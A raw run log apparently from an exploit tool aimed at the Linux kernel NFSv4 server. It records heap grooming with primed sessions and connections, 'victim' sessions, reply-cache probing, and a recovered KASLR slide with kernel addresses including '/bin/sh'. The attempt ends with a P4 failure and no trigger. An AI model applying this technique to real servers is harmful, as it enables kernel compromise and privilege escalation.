+  12.0s [D] mark w=36 -> succ 26 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  12.0s [D] mark w=37 -> succ 2 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  12.0s [D] mark w=38 -> succ 9 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  12.0s [D] mark w=39 -> succ 11 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  12.0s [D] mark w=40 -> succ 22 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  12.0s [D] mark w=41 -> succ 29 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  12.0s [A] page audit b1500b6b2247d5d15501000000000000: pairs=41/41 tail=1 veto=1 amb=0 -> bad=0 PURE
+  12.0s [wm] w=0 t=1: succ_off=0xae0, 12 record(s), 14/42 offsets -> rejected
+  12.0s [wm] arm 1->32 refused: the writer 1 of the pair 1->32 is an armed successor (GROUP_INFO): refusing to store on it
+  12.0s [wm] w=3 t=16: succ_off=0xea0, 2 record(s), 14/42 offsets -> rejected
+  12.0s [wm] wire map: w=4 -> t=33 at 0x420 (30 record(s)); 42 offsets, bijection OK
+  12.2s [P5] v015 page+1-only vote: 0x25a00000 hits=12 second=0 (accepted) ev=['+0x181a4c0', '+0x181a4c0', '+0x181a4c0', '+0x181a4c0', '+0x181a4c0', '+0x181a4c0']
+  12.2s [P5] v015 TOP window w=37->t=2 page1_bytes=4007 words=12(text=12 mod=0 heap=59 zero=197) gi=0/0 conns=48 hits=12 second=0 -> 0x25a00000 (accepted)
+  12.8s [P5] v015 page+1-only vote: 0x25a00000 hits=12 second=0 (accepted) ev=['+0x181a4c0', '+0x181a4c0', '+0x181a4c0', '+0x181a4c0', '+0x181a4c0', '+0x181a4c0']
+  12.8s [P5] v015 deep window w=3->t=16 page1_bytes=3815 words=12(text=12 mod=0 heap=59 zero=173) gi=0/0 conns=48 hits=12 second=0 -> 0x25a00000 (accepted)
+  12.8s [P5] v015: *** dedicated window votes _text=0xffffffffa6a00000 (hits=12 second=0 page1=4007) [1 accepted] ***
+  12.8s [P5] v015: *** dedicated window votes _text=0xffffffffa6a00000 (hits=12 second=0 page1=3815) [2 accepted] ***
+  13.0s [P5] KASLR slide 0x25a00000 (default:4/3x, pass 1, 2 accept(s)/2 window(s)): _text=0xffffffffa6a00000 cumh=0xffffffffa6a9cdc0 /bin/sh=0xffffffffa7a753d1
+  13.0s [GATE] P5    PASS
+  13.1s [D] mark w=0 -> succ 33 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  13.2s [D] w=1: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+  13.2s [D] mark w=2 -> succ 17 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  13.4s [D] mark w=3 -> succ 34 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  13.5s [D] mark w=4 -> succ 37 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  13.6s [D] mark w=5 -> succ 16 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  13.7s [D] mark w=6 -> succ 39 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  13.9s [D] mark w=7 -> succ 11 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  14.1s [D] mark w=8 -> succ 9 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  14.1s [D] mark w=9 -> succ 14 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  14.2s [D] mark w=10 -> succ 24 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  14.2s [D] mark w=11 -> succ 41 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  14.2s [D] mark w=12 -> succ 26 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  14.2s [D] mark w=13 -> succ 6 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  14.3s [D] mark w=14 -> succ 30 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  14.4s [D] mark w=15 -> succ 0 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  14.5s [D] mark w=16 -> succ 31 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  14.9s [D] mark w=17 -> succ 38 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  15.1s [D] mark w=18 -> succ 25 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  15.2s [D] mark w=19 -> succ 12 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  15.4s [D] mark w=20 -> succ 5 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  15.7s [D] mark w=21 -> succ 35 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  15.7s [D] mark w=22 -> succ 4 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  15.8s [D] mark w=23 -> succ 36 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  15.8s [D] mark w=24 -> succ 15 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  15.8s [D] mark w=25 -> succ 40 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  15.8s [D] mark w=26 -> succ 29 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  15.8s [D] mark w=27 -> succ 21 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.0s [D] mark w=28 -> succ 2 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.0s [D] mark w=29 -> succ 32 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.0s [D] mark w=30 -> succ 20 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.1s [D] mark w=31 -> succ 18 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.1s [D] mark w=32 -> succ 7 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.1s [D] mark w=33 -> succ 22 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.1s [D] mark w=34 -> succ 13 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.1s [D] mark w=35 -> succ 28 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.1s [D] mark w=36 -> succ 3 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.2s [D] mark w=37 -> succ 27 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.2s [D] mark w=38 -> succ 1 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.2s [D] mark w=39 -> succ 8 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.2s [D] mark w=40 -> succ 10 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.2s [D] mark w=41 -> succ 23 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  16.2s [A] page audit b1500b6b2247d5d15801000000000000: pairs=41/41 tail=1 veto=1 amb=0 -> bad=0 PURE
+  16.2s [P1] re-primed 41/41 disarmed slot(s) with AUTH_UNIX (uid 4242+idx, 14 gids): the base vote's uid test holds again
+  16.4s [P1] victim b1500b6b2247d5d15801000000000000 ident <Ident v016 gid=66584832> (42 primed, 41/42 writers proven by 714 mark(s), 29274 probe(s), bad=0; uid_base 4242)
+  16.4s [GATE] P1    PASS
+  16.5s [P2] w=0 t=33: no index-consistent (record, chunk) vote
+  16.5s [P2] w=2 t=17: no index-consistent (record, chunk) vote
+  16.6s [P2] w=3 t=34: no index-consistent (record, chunk) vote
+  16.7s [P2] w=4 t=37: no index-consistent (record, chunk) vote
+  16.8s [P2] w=5 t=16: no index-consistent (record, chunk) vote
+  16.9s [P2] w=6 t=39: no index-consistent (record, chunk) vote
+  17.3s [P2] w=7 t=11: no index-consistent (record, chunk) vote
+  17.4s [P2] w=8 t=9: no index-consistent (record, chunk) vote
+  17.6s [P2] w=9 t=14: no index-consistent (record, chunk) vote
+  17.6s [P2] w=10 t=24: no index-consistent (record, chunk) vote
+  17.7s [P2] w=11 t=41: no index-consistent (record, chunk) vote
+  17.7s [P2] w=12 t=26: no index-consistent (record, chunk) vote
+  17.7s [P2] w=13 t=6: no index-consistent (record, chunk) vote
+  17.8s [P2] w=14 t=30: no index-consistent (record, chunk) vote
+  17.9s [P2] w=15 t=0: no index-consistent (record, chunk) vote
+  18.0s [P2] w=16 t=31: no index-consistent (record, chunk) vote
+  18.0s [P2] every mark-proven pair tried (16): no anchor in 0x6c0..0xe40 with >=3 records above it
+  18.0s [P2g] w=0 t=33: succ_off=0xb40 but the graph gives 13/42 offsets (not a bijection)
+  18.0s [P2g] w=2 t=17: succ_off=0xea0 but the graph gives 13/42 offsets (not a bijection)
+  18.0s [P2g] deep anchor 0xde0: graph is not a bijection
+  18.0s [P2g] w=4 t=37: succ_off=0xc60 but the graph gives 13/42 offsets (not a bijection)
+  18.0s [P2g] WIRE MAP (no base vote): w=5 -> t=16 succ_off=0x7e0 (20 record(s) above, 2087 B of page+1); the 42 offsets are a bijection onto the 0x60 grid
+  18.0s [GATE] P2    PASS
+  18.0s [P3] WIDE anchor kept at 0x7e0 (20 record(s) above, 2087 B of page+1; preferred 0xde0)
+  18.0s [GATE] P3    PASS
+  18.1s [P4] groom: b1500b6b2247d5d15901000000000000 primed 42 slots with 14-gid creds
+  18.1s [P4] groom: b1500b6b2247d5d15a01000000000000 primed 42 slots with 14-gid creds
+  18.1s [P4] groom: b1500b6b2247d5d15b01000000000000 primed 42 slots with 14-gid creds
+  18.1s [P4] groom: b1500b6b2247d5d15c01000000000000 primed 42 slots with 14-gid creds
+  18.1s [C] groom estimate: 64 conn(s) requested, 48 temp socket(s) already used, hard cap 220
+  18.1s [P4] groom: 64 singleton nfsd4_conns on fresh transports
+  18.1s [C] conn census (groom): groom=112 landing=0 total=112 cap=220 (108 left)
+  18.1s [P4] watched page ?: predicate rejected (no single base with >=2 index-consistent pairing(s): no index-consistent (record, chunk) vote; {'zero': 32})
+  18.2s [P4] watched page ?: predicate rejected (no single base with >=2 index-consistent pairing(s): no index-consistent (record, chunk) vote; {'zero': 32})
+  18.2s [GATE] P4    FAIL -- returned None
+  18.2s [!] victim 0: no usable watched page
+  18.2s [D] mark w=0 -> succ 4 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.2s [D] mark w=1 -> succ 2 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.2s [D] mark w=2 -> succ 7 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.2s [D] mark w=3 -> succ 31 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.2s [D] mark w=4 -> succ 8 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=5 -> succ 33 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=6 -> succ 15 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=7 -> succ 37 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=8 -> succ 30 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=9 -> succ 3 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=10 -> succ 1 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=11 -> succ 20 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=12 -> succ 34 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=13 -> succ 18 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=14 -> succ 35 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=15 -> succ 10 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=16 -> succ 23 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=17 -> succ 12 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.3s [D] mark w=18 -> succ 41 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=19 -> succ 24 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] w=20: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+  18.4s [D] mark w=21 -> succ 40 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=22 -> succ 21 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=23 -> succ 38 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=24 -> succ 11 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=25 -> succ 32 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=26 -> succ 5 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=27 -> succ 16 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=28 -> succ 14 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=29 -> succ 17 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=30 -> succ 13 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=31 -> succ 22 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=32 -> succ 9 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=33 -> succ 36 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=34 -> succ 28 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=35 -> succ 19 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=36 -> succ 39 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=37 -> succ 27 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=38 -> succ 25 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=39 -> succ 0 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=40 -> succ 29 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [D] mark w=41 -> succ 6 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  18.4s [A] page audit b1500b6b2247d5d15f01000000000000: pairs=41/41 tail=1 veto=1 amb=0 -> bad=0 PURE
+  18.4s [P1] re-primed 41/41 disarmed slot(s) with AUTH_UNIX (uid 4242+idx, 14 gids): the base vote's uid test holds again
+  18.5s [P1] victim b1500b6b2247d5d15f01000000000000 ident <Ident v017 gid=66912512> (42 primed, 41/42 writers proven by 756 mark(s), 30996 probe(s), bad=0; uid_base 4242)
+  18.5s [GATE] P1    PASS
+  18.5s [P2] w=0 t=4: no index-consistent (record, chunk) vote
+  18.7s [P2] w=1 t=2: no index-consistent (record, chunk) vote
+  18.9s [P2] w=2 t=7: no index-consistent (record, chunk) vote
+  19.0s [P2] w=3 t=31: no index-consistent (record, chunk) vote
+  19.1s [P2] w=4 t=8: no index-consistent (record, chunk) vote
+  19.1s [P2] w=5 t=33: no index-consistent (record, chunk) vote
+  19.2s [P2] w=6 t=15: no index-consistent (record, chunk) vote
+  19.3s [P2] w=7 t=37: no index-consistent (record, chunk) vote
+  19.4s [P2] w=8 t=30: no index-consistent (record, chunk) vote
+  19.6s [P2] w=9 t=3: no index-consistent (record, chunk) vote
+  19.7s [P2] w=10 t=1: no index-consistent (record, chunk) vote
+  19.7s [P2] w=11 t=20: succ_off 0xf60 is not a usable mid-page anchor (0 record(s) above it, 4007 B of page+1)
+  19.8s [P2] w=12 t=34: no index-consistent (record, chunk) vote
+  19.8s [P2] w=13 t=18: no index-consistent (record, chunk) vote
+  19.8s [P2] w=14 t=35: no index-consistent (record, chunk) vote
+  19.9s [P2] w=15 t=10: no index-consistent (record, chunk) vote
+  19.9s [P2] every mark-proven pair tried (16): no anchor in 0x6c0..0xe40 with >=3 records above it
+  19.9s [P2g] w=0 t=4: succ_off=0x240 but the graph gives 37/42 offsets (not a bijection)
+  19.9s [P2g] w=1 t=2: succ_off=0x600 but the graph gives 37/42 offsets (not a bijection)
+  19.9s [P2g] w=2 t=7: succ_off=0x660 but the graph gives 37/42 offsets (not a bijection)
+  19.9s [P2g] w=3 t=31: succ_off=0xa20 but the graph gives 37/42 offsets (not a bijection)
+  19.9s [P2g] w=4 t=8: succ_off=0x2a0 but the graph gives 37/42 offsets (not a bijection)
+  20.0s [P2g] deep anchor 0xde0: graph is not a bijection
+  20.0s [P2g] w=6 t=15: succ_off=0x4e0 but the graph gives 37/42 offsets (not a bijection)
+  20.0s [P2g] w=7 t=37: succ_off=0x6c0 but the graph gives 37/42 offsets (not a bijection)
+  20.0s [P2g] w=8 t=30: succ_off=0x300 but the graph gives 37/42 offsets (not a bijection)
+  20.0s [P2g] w=9 t=3: succ_off=0x9c0 but the graph gives 37/42 offsets (not a bijection)
+  20.0s [P2g] w=10 t=1: succ_off=0x5a0 but the graph gives 37/42 offsets (not a bijection)
+  20.0s [P2g] w=11 t=20: 0 record(s), succ_off=0xf60 -> not usable
+  20.0s [P2g] w=12 t=34: succ_off=0xcc0 but the graph gives 37/42 offsets (not a bijection)
+  20.0s [P2g] w=13 t=18: succ_off=0x3c0 but the graph gives 37/42 offsets (not a bijection)
+  20.0s [P2g] w=14 t=35: succ_off=0xde0 but the graph gives 37/42 offsets (not a bijection)
+  20.0s [P2g] w=15 t=10: succ_off=0x540 but the graph gives 37/42 offsets (not a bijection)
+  20.0s [P2g] every mark-proven pair tried (16): no geometry anchor
+  20.0s [GATE] P2    FAIL -- returned False
+  20.0s [!] victim 1: no usable anchor (the base vote needs the victim's own group_infos in page+1)
+  20.0s [D] mark w=0 -> succ 21 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.0s [D] mark w=1 -> succ 34 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.0s [D] mark w=2 -> succ 27 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.0s [D] mark w=3 -> succ 4 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.0s [D] mark w=4 -> succ 29 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] w=5: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+  20.1s [D] mark w=6 -> succ 1 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=7 -> succ 30 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=8 -> succ 33 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=9 -> succ 2 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=10 -> succ 35 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=11 -> succ 41 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=12 -> succ 13 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=13 -> succ 38 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=14 -> succ 20 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=15 -> succ 40 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=16 -> succ 9 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=17 -> succ 31 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=18 -> succ 8 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=19 -> succ 32 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=20 -> succ 3 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=21 -> succ 36 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.1s [D] mark w=22 -> succ 25 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.2s [D] mark w=23 -> succ 17 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.2s [D] mark w=24 -> succ 6 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.2s [D] mark w=25 -> succ 28 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.3s [D] mark w=26 -> succ 16 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.3s [D] mark w=27 -> succ 0 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.3s [D] mark w=28 -> succ 11 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.3s [D] mark w=29 -> succ 18 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.3s [D] mark w=30 -> succ 39 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [D] mark w=31 -> succ 24 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [D] mark w=32 -> succ 7 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [D] mark w=33 -> succ 23 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [D] mark w=34 -> succ 5 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [D] mark w=35 -> succ 12 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [D] mark w=36 -> succ 14 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [D] mark w=37 -> succ 19 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [D] mark w=38 -> succ 26 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [D] mark w=39 -> succ 10 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [D] mark w=40 -> succ 22 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [D] mark w=41 -> succ 37 (STORE_OK, 68 B copy); disarmed through w, next seqid on succ=0x1
+  20.4s [A] page audit b1500b6b2247d5d16201000000000000: pairs=41/41 tail=1 veto=1 amb=0 -> bad=0 PURE
+  20.4s [P1] re-primed 41/41 disarmed slot(s) with AUTH_UNIX (uid 4242+idx, 14 gids): the base vote's uid test holds again
+  20.4s [P1] victim b1500b6b2247d5d16201000000000000 ident <Ident v018 gid=66978048> (42 primed, 41/42 writers proven by 798 mark(s), 32718 probe(s), bad=0; uid_base 4242)
+  20.4s [GATE] P1    PASS
+  20.5s [P2] w=0 t=21: no index-consistent (record, chunk) vote
+  20.5s [P2] w=1 t=34: succ_off 0xf00 is not a usable mid-page anchor (1 record(s) above it, 3911 B of page+1)
+  20.6s [P2] w=2 t=27: no index-consistent (record, chunk) vote
+  20.7s [P2] w=3 t=4: no index-consistent (record, chunk) vote
+  20.8s [P2] w=4 t=29: no index-consistent (record, chunk) vote
+  20.8s [P2] w=6 t=1: no index-consistent (record, chunk) vote
+  20.8s [P2] w=7 t=30: no index-consistent (record, chunk) vote
+  20.9s [P2] w=8 t=33: no index-consistent (record, chunk) vote
+  21.1s [P2] w=9 t=2: no index-consistent (record, chunk) vote
+  21.2s [P2] w=10 t=35: no index-consistent (record, chunk) vote
+  21.2s [P2] w=11 t=41: no index-consistent (record, chunk) vote
+  21.3s [P2] w=12 t=13: no index-consistent (record, chunk) vote
+  21.4s [P2] w=13 t=38: no index-consistent (record, chunk) vote
+  21.4s [P2] w=14 t=20: no index-consistent (record, chunk) vote
+  21.4s [P2] w=15 t=40: succ_off 0x60 is not a usable mid-page anchor (40 record(s) above it, 167 B of page+1)
+  21.5s [P2] w=16 t=9: no index-consistent (record, chunk) vote
+  21.5s [P2] every mark-proven pair tried (16): no anchor in 0x6c0..0xe40 with >=3 records above it
+  21.5s [P2g] w=0 t=21: succ_off=0x900 but the graph gives 19/42 offsets (not a bijection)
+  21.5s [P2g] w=1 t=34: 1 record(s), succ_off=0xf00 -> not usable
+  21.5s [P2g] WIRE MAP (no base vote): w=2 -> t=27 succ_off=0x840 (19 record(s) above, 2183 B of page+1); the 42 offsets are a bijection onto the 0x60 grid
+  21.5s [GATE] P2    PASS
+  21.5s [P3] WIDE anchor kept at 0x840 (19 record(s) above, 2183 B of page+1; preferred 0xde0)
+  21.5s [GATE] P3    PASS
+  21.5s [P4] groom: b1500b6b2247d5d16301000000000000 primed 42 slots with 14-gid creds
+  21.6s [P4] groom: b1500b6b2247d5d16401000000000000 primed 42 slots with 14-gid creds
+  21.6s [P4] groom: b1500b6b2247d5d16501000000000000 primed 42 slots with 14-gid creds
+  21.6s [P4] groom: b1500b6b2247d5d16601000000000000 primed 42 slots with 14-gid creds
+  21.6s [C] groom estimate: 64 conn(s) requested, 112 temp socket(s) already used, hard cap 220
+  21.6s [P4] groom: 64 singleton nfsd4_conns on fresh transports
+  21.6s [C] conn census (groom): groom=176 landing=0 total=176 cap=220 (44 left)
+  21.7s [P4] watched page ?: predicate rejected (no single base with >=2 index-consistent pairing(s): no index-consistent (record, chunk) vote; {'zero': 34})
+  21.7s [P4] watched page ?: predicate rejected (no single base with >=2 index-consistent pairing(s): no index-consistent (record, chunk) vote; {'zero': 34})
+  21.7s [GATE] P4    FAIL -- returned None
+  21.7s [!] victim 2: no usable watched page
+  21.7s ========================================================================
+  21.7s SUMMARY: NO-TRIGGER  40709 RPCs in 21.7s (1876/s), 30 window(s), 0 lease renewal(s)
+  21.7s   rpc: arm1=141, arm2=141, bind_conn=848, create_session=1, create_victim=3, disarm=811, disarm-p2-reject=48, disarm-p2g-bij=18, disarm-p2g-deep-bij=2, disarm-p2g-shallow=2, disarm-wm=39, exchange_id=1, export_fh=1, fillprobe=2940, groom_session=8, guard=19, lookup_fh=1, mark=798, prime=1770, probe=32718, reclaim_complete=1, replay=173, reprime=171, sacrifice=19, sacrifice_destroy=19, slide_session=16
+  21.7s   P0: {'clid': 'b1500b6b2247d5d1', 'carrier': 'b1500b6b2247d5d12501000000000000', 'cached': 100, 'maxreqs': 4, 'reclaim_complete': 0}
+  21.7s   P1: {'sid': 'b1500b6b2247d5d16201000000000000', 'ident': 'v018', 'gid_base': 66978048, 'uid_base': 4242, 'primed': 42, 'pairs': 41, 'marks': 798, 'probes': 32718, 'bad': 0}
+  21.7s   P2: {'w': 2, 't': 27, 'succ_off': 2112, 'records': 19, 'labelled': 42, 'bijection': True, 'base_vote': False, 'tried': 3}
+  21.7s   P3: {'succ_off': 2112, 'kept': True, 'wide': True}
+  21.7s   P5: {'slide': '0x25a00000', 'profile': 'default', 'pass_used': 1, 'accepts': 2, 'windows': 2, 'victims': 16, 'best_hits': 12, 'second': 0, 'fill': 0, 'sacrifices': 16, 'filler_marks': 0, 'arms_ok': 67, 'arms_fail': 2}
+  21.7s   timings(s): p0=0.0, p1=20.4, p2=21.5, p3=21.5, p5=13.0
+  21.7s   slide: 0x25a00000 (dedicated windows only: 2/6 accepted, 6 page window(s) refused)
+  21.7s   discovery: 798 mark(s), 32718 probe(s), 141 two-store arm(s); 756 (sid,idx) offset(s) mapped
+  21.7s   pin: cpu=0 how=already allowed=[0]
+  21.7s   leases: 0 replay renewal(s), 0 keepalive(s) on X's own session
+  21.7s   temp conns: 176/220 (176 groom, 0 landing)
+  21.7s   abandoned victims (never destroyed): ['b1500b6b2247d5d15801000000000000', 'b1500b6b2247d5d16201000000000000']
+  21.7s   gates: P0=ok P5=ok P1=ok P2=ok P3=ok P4=FAIL P1=ok P2=FAIL P1=ok P2=ok P3=ok P4=FAIL
+  21.7s   first failing gate: P4
+  21.7s   discovery: 798 mark(s) -> 93 arm(s) OK / 2 refused; stores OK=1577 10076=0; primes failed=0; windows logged=28
+  21.7s   slide windows: 28 voted, 2 accepted; page1_bytes=[4007, 3815, 4007, 3815, 4007, 3815, 4007, 3815, 4007, 3815, 4007, 3815]
+[tf2] attempt 7: first_fail=P4 gates=+++++-+-+++-
